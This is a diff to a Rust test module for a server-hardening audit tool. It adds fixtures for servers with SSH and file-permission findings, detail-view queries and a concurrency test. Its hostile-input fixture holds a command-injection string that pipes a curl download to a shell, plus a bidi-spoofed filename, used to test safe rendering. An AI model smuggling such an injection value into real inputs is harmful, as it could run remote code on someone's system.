@@ -3,6 +3,8 @@
 use std::collections::BTreeMap;
 use std::fs;
 use std::path::{Path, PathBuf};
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::thread;
 use std::time::{Duration, Instant};
 
 use checks::Library;
@@ -11,27 +13,28 @@ use gateway::scope::{Scope, parse};
 use protocol::plan_block::{format_utc, parse_utc};
 use serde_json::{Value, json};
 
+use crate::detail::{Needs, Question, detail};
 use crate::fold::Fold;
 use crate::follow::{Follow, Paths, unix_now};
 use crate::list::{Hidden, List, Live, Progress, Silence, hidden, shown};
 use crate::source::{Trouble, View};
 use crate::support::{LOGIN, TempDir, append, complete, event, planned, result, run, whole};
 
-const ROOT: &str = "ssh-root-login-off";
+pub(crate) const ROOT: &str = "ssh-root-login-off";
 const EMPTY: &str = "ssh-empty-passwords-off";
 /// 2026-12-24T09:41:00Z.
-const NOW: u64 = 1_798_105_260;
-const HOUR: u64 = 60 * 60;
+pub(crate) const NOW: u64 = 1_798_105_260;
+pub(crate) const HOUR: u64 = 60 * 60;
 const DAY: u64 = 24 * HOUR;
 const KEY: &str =
     "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIJJMxwkNMB5ymiGms7byjP5enLOf1/+LHWnDXBMI/E8S";
 
-fn time(seconds: u64) -> String {
+pub(crate) fn time(seconds: u64) -> String {
     format_utc(seconds).unwrap()
 }
 
 /// The time so many hours before now.
-fn ago(hours: u64) -> String {
+pub(crate) fn ago(hours: u64) -> String {
     time(NOW - hours * HOUR)
 }
 
@@ -40,7 +43,7 @@ fn scope(names: &[&str]) -> Scope {
     parse(&scope_text(names)).unwrap()
 }
 
-fn scope_text(names: &[&str]) -> String {
+pub(crate) fn scope_text(names: &[&str]) -> String {
     let tables = names.iter().map(|name| {
         format!(
             "[[target]]\nname = \"{name}\"\nhost = \"{name}.example\"\nhost_key = \"{KEY}\"\n\
@@ -51,23 +54,26 @@ fn scope_text(names: &[&str]) -> String {
 }
 
 /// A record in memory, as one fold.
-struct Record {
-    fold: Fold,
-    seq: u64,
-    scope: Scope,
+pub(crate) struct Record {
+    pub(crate) fold: Fold,
+    pub(crate) seq: u64,
+    pub(crate) scope: Scope,
+    /// Every line, the one with `seq` 1 first.
+    pub(crate) lines: Vec<Value>,
 }
 
 impl Record {
-    fn new(names: &[&str]) -> Record {
+    pub(crate) fn new(names: &[&str]) -> Record {
         Record {
             fold: Fold::default(),
             seq: 0,
             scope: scope(names),
+            lines: Vec::new(),
         }
     }
 
     /// Adds the lines as the gateway writes them for the machines of the scope file.
-    fn add(&mut self, events: impl IntoIterator<Item = Event>) {
+    pub(crate) fn add(&mut self, events: impl IntoIterator<Item = Event>) {
         for mut event in events {
             if let Some(hosts) = event.outputs["hosts"].as_object_mut() {
                 for (name, host) in hosts {
@@ -78,12 +84,14 @@ impl Record {
             }
             self.seq += 1;
             let line = event.to_line(self.seq, ZERO_FINGERPRINT);
-            self.fold.line(&serde_json::from_str(&line).unwrap());
+            let line = serde_json::from_str(&line).unwrap();
+            self.fold.line(&line);
+            self.lines.push(line);
         }
     }
 
     /// A complete run of `check` on these servers, each with the lines of its checks.
-    fn check(&mut self, time: &str, servers: &[(&str, &[(&str, &str)])]) {
+    pub(crate) fn check(&mut self, time: &str, servers: &[(&str, &[(&str, &str)])]) {
         let on: Vec<&str> = servers.iter().map(|(name, _)| *name).collect();
         let id = format!("run-{}", self.seq);
         self.add([run(time, "check", &id, "started", "strict", &on)]);
@@ -98,7 +106,7 @@ impl Record {
         self.add([run(time, "check", &id, "complete", "strict", &on)]);
     }
 
-    fn retest(&mut self, time: &str, server: &str, checks: &[(&str, &str)]) {
+    pub(crate) fn retest(&mut self, time: &str, server: &str, checks: &[(&str, &str)]) {
         let id = format!("run-{}", self.seq);
         self.add([run(time, "retest", &id, "started", "", &[server])]);
         for (check, state) in checks {
@@ -108,7 +116,7 @@ impl Record {
     }
 
     /// A plan for `LOGIN`, and then these `outcome` or `intent` lines of its `apply` and `reverse`.
-    fn fix(&mut self, server: &str, id: &str, lines: &[(&str, &str, &str)]) {
+    pub(crate) fn fix(&mut self, server: &str, id: &str, lines: &[(&str, &str, &str)]) {
         self.add([planned(lines[0].0, id, server)]);
         for (time, action, state) in lines {
             let (kind, state) = match State::from_name(state) {
@@ -125,17 +133,44 @@ impl Record {
     }
 
     fn list_of(&self, live: &Live, whole: bool, now: u64) -> List {
-        let view = View {
+        let library = Library::built_in().unwrap();
+        shown(&self.view(whole), &self.scope, &library, live, now)
+    }
+
+    fn view(&self, whole: bool) -> View<'_> {
+        View {
             fold: &self.fold,
             whole,
             checked: if whole { 100 } else { 40 },
             total: 100,
             taken_back: None,
-        };
-        shown(&view, &self.scope, &Library::built_in().unwrap(), live, now)
+        }
     }
 
-    fn row(&self, server: &str) -> Value {
+    /// The detail with the values from the lines of the record.
+    pub(crate) fn detail(&self, server: &str, check: Option<&str>) -> Option<Value> {
+        let (mut answer, needs) = self.states(server, check)?;
+        needs
+            .fill(&mut answer, |from, to| {
+                let place = |seq: u64| usize::try_from(seq).unwrap();
+                Ok(self.lines[place(from) - 1..place(to)].to_vec())
+            })
+            .unwrap();
+        Some(answer)
+    }
+
+    /// The detail without the values.
+    pub(crate) fn states(&self, server: &str, check: Option<&str>) -> Option<(Value, Needs)> {
+        let question = Question {
+            server: server.to_string(),
+            check: check.map(str::to_string),
+        };
+        let library = Library::built_in().unwrap();
+        let view = self.view(self.fold.whole());
+        detail(&view, &self.scope, &library, &question, NOW)
+    }
+
+    pub(crate) fn row(&self, server: &str) -> Value {
         self.list(&Live::default()).servers[server].clone()
     }
 }
@@ -166,10 +201,10 @@ fn marks(row: &Value) -> String {
     marks.collect::<Vec<_>>().join(", ")
 }
 
-const CLEAN: &[(&str, &str)] = &[(LOGIN, "clean"), (ROOT, "clean")];
-const BAD: &[(&str, &str)] = &[(LOGIN, "finding"), (ROOT, "clean")];
+pub(crate) const CLEAN: &[(&str, &str)] = &[(LOGIN, "clean"), (ROOT, "clean")];
+pub(crate) const BAD: &[(&str, &str)] = &[(LOGIN, "finding"), (ROOT, "clean")];
 const TWO: &[(&str, &str)] = &[(LOGIN, "finding"), (ROOT, "finding")];
-const FAILED: &[(&str, &str)] = &[("", "unreachable")];
+pub(crate) const FAILED: &[(&str, &str)] = &[("", "unreachable")];
 
 /// Each row names what a wrong list says.
 #[test]
@@ -636,7 +671,11 @@ fn the_parts_of_a_row_are_in_the_order_of_the_report() {
     assert_eq!(parts, [EMPTY, "no-such-check", "cron-d-perms"]);
     assert_eq!(
         row["parts"][0]["title"],
-        "SSH refuses accounts with an empty password"
+        "A login with an empty password is allowed"
+    );
+    assert_eq!(
+        (&row["parts"][0]["plain"], &row["parts"][2]["plain"]),
+        (&json!(true), &json!(false))
     );
     assert_eq!(
         row["count"],
@@ -768,8 +807,33 @@ fn the_list_follows_the_files() {
         }
     };
     until("clean");
-    check(1, BAD);
-    until("problem");
+    // Questions without a pause do not stop the thread from following the record.
+    let over = AtomicBool::new(false);
+    let question = |check: Option<&str>| Question {
+        server: "a".to_string(),
+        check: check.map(str::to_string),
+    };
+    thread::scope(|scope| {
+        for _ in 0..4 {
+            scope.spawn(|| {
+                while !over.load(Ordering::SeqCst) {
+                    follow.ask(question(None), Duration::from_secs(60));
+                }
+            });
+        }
+        check(1, BAD);
+        until("problem");
+        over.store(true, Ordering::SeqCst);
+    });
+    let detail = follow.ask(question(Some(LOGIN)), Duration::from_secs(60));
+    let problem = &detail.unwrap().unwrap()["problem"];
+    assert_eq!(
+        (
+            &problem["standing"]["case"],
+            &problem["values"]["all"][0]["text"]
+        ),
+        (&json!("problem"), &json!(["read-value"]))
+    );
 }
 
 // The saved answers that the tests of the page use.
@@ -876,7 +940,168 @@ fn few() -> Record {
     record
 }
 
-/// One server whose finding has five hostile texts.
+/// A line of a check in [`Record::look`]: the check, its state, its items, and the value of its read.
+type Looked<'a> = (&'a str, &'a str, &'a [&'a str], &'a str);
+
+impl Record {
+    /// A complete run on one server, with the `read` lines of its checks. The newest run has every other
+    /// check of the profile too, as clean.
+    fn look(&mut self, hours: u64, server: &str, newest: bool, checks: &[Looked]) {
+        let library = Library::built_in().unwrap();
+        let profile = self.scope.get(server).unwrap().profile.clone();
+        let (at, id) = (ago(hours), format!("run-{}", self.seq));
+        self.add([run(&at, "check", &id, "started", &profile, &[server])]);
+        let read = |fact: &str, value: &str| {
+            let outputs =
+                json!({"fact": fact, "argument": null, "status": "complete", "value": value});
+            event(&at, Kind::Read, "check", &id, Some(server), outputs, None)
+        };
+        self.add([read("os_release", "debian 13")]);
+        let system = self.seq;
+        let others = library.profile(&profile).unwrap().into_iter();
+        let others = others.map(|check| check.id()).filter(|id| {
+            let own = checks.iter().any(|(check, ..)| check == id);
+            !own && (newest || [LOGIN, ROOT].contains(id))
+        });
+        let others = others.map(|id| (id, "clean", &[][..], ""));
+        for (check, state, items, value) in checks.iter().copied().chain(others) {
+            let mut line = result(&at, "check", &id, server, check, state);
+            line.outputs["os_release"] = json!("debian 13");
+            line.outputs["reads"] = json!([system]);
+            let items = items.iter().map(|key| json!({"key": key, "fields": []}));
+            line.outputs["items"] = items.collect();
+            line.outputs["results"] = json!([]);
+            if let Some(required) = value.strip_prefix("needs ") {
+                line.outputs["reason"] = json!("requirement_not_met");
+                line.outputs["requirement"] = json!(required);
+            } else if state == "check_failed" {
+                line.outputs["results"] = json!([{
+                    "fact": "file_state",
+                    "argument": value,
+                    "value": null,
+                    "read_reason": "cannot_read",
+                    "detail": "permission denied",
+                }]);
+                line.outputs["reads"] = json!([]);
+            } else if !value.is_empty() {
+                let fact = check.split('-').next().unwrap();
+                self.add([read(&format!("{fact}_settings"), value)]);
+                line.outputs["reads"] = json!([system, self.seq]);
+            }
+            self.add([line]);
+        }
+        self.add([run(&at, "check", &id, "complete", &profile, &[server])]);
+    }
+}
+
+/// A server of each kind that the screens of one server and of one problem tell apart.
+fn cases() -> Record {
+    const DROPIN: Looked = (
+        "ssh-dropin-perms",
+        "finding",
+        &["/etc/ssh/sshd_config.d/50-cloud-init.conf"],
+        "/etc/ssh/sshd_config.d/50-cloud-init.conf regular root root 0644",
+    );
+    const PASSWORD: Looked = (
+        LOGIN,
+        "finding",
+        &["password"],
+        "port 22\npasswordauthentication yes\nkbdinteractiveauthentication no\nusepam yes",
+    );
+    let mut record = Record::new(&[
+        "app-01", "app-02", "box-01", "cache-01", "cron-01", "db-01", "lab-01", "log-01",
+        "mail-01", "new-01", "old-01", "web-01", "web-02",
+    ]);
+    for target in &mut record.scope.targets {
+        match &*target.name {
+            "box-01" => target.profile = "custom-1".to_string(),
+            "lab-01" => target.profile = "baseline".to_string(),
+            _ => {}
+        }
+    }
+    for hours in (0..12).rev().map(|n| n * 12 + 1) {
+        let newest = hours == 1;
+        record.look(hours, "app-01", newest, &[]);
+        let journalctl: &[Looked] = &[(
+            "files-journalctl",
+            "finding",
+            &["/usr/bin/journalctl"],
+            "/usr/bin/journalctl regular admin root 0775",
+        )];
+        record.look(
+            hours,
+            "app-02",
+            newest,
+            if hours < 30 { journalctl } else { &[] },
+        );
+        let old_helper: &[Looked] = &[
+            ("cron-d-perms", "not_checked", &[], ""),
+            (
+                "pam-faillock-deny",
+                "not_checked",
+                &[],
+                "needs pam-faillock-present",
+            ),
+        ];
+        record.look(hours, "cache-01", newest, old_helper);
+        let cron: &[Looked] = &[(
+            "cron-active",
+            "finding",
+            &["cron.service"],
+            "inactive disabled",
+        )];
+        record.look(hours, "cron-01", newest, cron);
+        if hours > 30 {
+            record.look(hours, "db-01", hours == 37, &[]);
+        } else {
+            let failed: &[(&str, &str)] = &[("", "unreachable")];
+            record.check(&ago(hours), &[("db-01", failed)]);
+        }
+        record.look(hours, "lab-01", newest, &[]);
+        record.look(hours, "log-01", newest, &[PASSWORD]);
+        if hours < 30 {
+            record.look(hours, "mail-01", newest, &[]);
+        } else {
+            record.look(hours, "mail-01", newest, &[PASSWORD]);
+            if hours == 37 {
+                record.fix("mail-01", "p-mail-01", &[(&ago(30), "apply", "applied")]);
+            }
+        }
+        if hours >= 80 {
+            record.look(hours, "old-01", hours < 90, &[]);
+        }
+        let web: &[Looked] = &[
+            PASSWORD,
+            DROPIN,
+            (
+                "accounts-root-gid0",
+                "finding",
+                &["admin", "backup"],
+                "admin 0\nbackup 0",
+            ),
+            ("cron-d-perms", "check_failed", &[], "/etc/cron.d"),
+            ("ssh-use-pam", "not_checked", &[], ""),
+        ];
+        record.look(hours, "web-01", newest, if hours < 60 { web } else { &[] });
+        if hours > 40 {
+            record.look(hours, "web-02", hours < 50, &[PASSWORD]);
+        }
+    }
+    let half = time(NOW - HOUR / 2);
+    record.fix("log-01", "p-log-01", &[(&half, "apply", "applied")]);
+    record.add([event(
+        &half,
+        Kind::Outcome,
+        "reverse",
+        "p-mail-01",
+        Some("mail-01"),
+        json!({}),
+        State::from_name("reversed"),
+    )]);
+    record
+}
+
+/// One server whose finding has five hostile texts, which are in the value too.
 fn hostile() -> Record {
     let mut record = Record::new(&["kiosk-01"]);
     record.add([run(
@@ -890,6 +1115,10 @@ fn hostile() -> Record {
     let mut line = result(&ago(2), "check", "h", "kiosk-01", "cron-d-perms", "finding");
     line.outputs["items"] = HOSTILE.iter().map(|key| json!({"key": key})).collect();
     line.outputs["items"][2]["key"] = json!("A".repeat(1024 * 1024));
+    let mut value = HOSTILE.join("\n");
+    value.push_str(&"A".repeat(1024 * 1024));
+    line.outputs["results"][0]["value"] = json!(value);
+    line.outputs["os_release"] = json!(HOSTILE[0]);
     record.add([
         line,
         run(&ago(2), "check", "h", "complete", "strict", &["kiosk-01"]),
@@ -903,6 +1132,39 @@ const HOSTILE: [&str; 5] = [
     "",
     "backup\u{202E}hs.lru\u{202C}.txt",
     "root$(curl example.invalid|sh);`id`",
+];
+
+/// The details that the tests and the pictures of the page use, by the end of their address.
+const CASES: [&str; 29] = [
+    "app-01",
+    "app-01?check=ssh-password-login",
+    "app-02",
+    "app-02?check=files-journalctl",
+    "box-01",
+    "box-01?check=ssh-password-login",
+    "cache-01",
+    "cache-01?check=cron-d-perms",
+    "cron-01",
+    "cron-01?check=cron-active",
+    "db-01",
+    "db-01?check=ssh-password-login",
+    "lab-01",
+    "lab-01?check=ssh-gssapi-off",
+    "log-01",
+    "log-01?check=ssh-password-login",
+    "mail-01",
+    "mail-01?check=ssh-password-login",
+    "new-01",
+    "new-01?check=ssh-password-login",
+    "old-01",
+    "old-01?check=ssh-password-login",
+    "web-01",
+    "web-01?check=accounts-root-gid0",
+    "web-01?check=cron-d-perms",
+    "web-01?check=ssh-dropin-perms",
+    "web-01?check=ssh-password-login",
+    "web-02",
+    "web-02?check=ssh-password-login",
 ];
 
 /// The saved answers, by file name.
@@ -958,7 +1220,20 @@ fn answers() -> BTreeMap<&'static str, Value> {
         older.check(&ago(hours), &[("app-01", CLEAN), ("web-01", BAD)]);
     }
 
-    let mut hostile = answer(hostile().list(&normal));
+    let cases = cases();
+    let hostile_record = hostile();
+    let details = |record: &Record, asked: &[&str]| -> Value {
+        let details = asked.iter().map(|asked| {
+            let (server, check) = match asked.split_once("?check=") {
+                Some((server, check)) => (server, Some(check)),
+                None => (*asked, None),
+            };
+            (asked.to_string(), record.detail(server, check).unwrap())
+        });
+        Value::Object(details.collect())
+    };
+
+    let mut hostile = answer(hostile_record.list(&normal));
     hostile["user"] = json!(crate::text::safe(HOSTILE[4]));
 
     let hidden = |trouble: &Trouble| {
@@ -976,6 +1251,19 @@ fn answers() -> BTreeMap<&'static str, Value> {
             answer(Record::new(&["app-01", "db-01", "web-01"]).list(&normal)),
         ),
         ("none", answer(Record::new(&[]).list(&normal))),
+        ("cases", answer(cases.list(&normal))),
+        ("cases-details", details(&cases, &CASES)),
+        (
+            "older-details",
+            details(&older, &["db-01", "db-01?check=ssh-password-login"]),
+        ),
+        (
+            "hostile-details",
+            details(
+                &hostile_record,
+                &["kiosk-01", "kiosk-01?check=cron-d-perms"],
+            ),
+        ),
         ("older", answer(older.list_of(&normal, false, NOW))),
         ("hostile", hostile),
         ("broken", hidden(&broken())),
@@ -983,7 +1271,7 @@ fn answers() -> BTreeMap<&'static str, Value> {
     ])
 }
 
-/// One line for each key and for each server, so that a change of a file can be read.
+/// One line for each key, which is a detail in a file of details, and for each server, so that a change of a file can be read.
 fn text(answer: &Value) -> String {
     let mut lines = Vec::new();
     for (key, value) in answer.as_object().unwrap() {
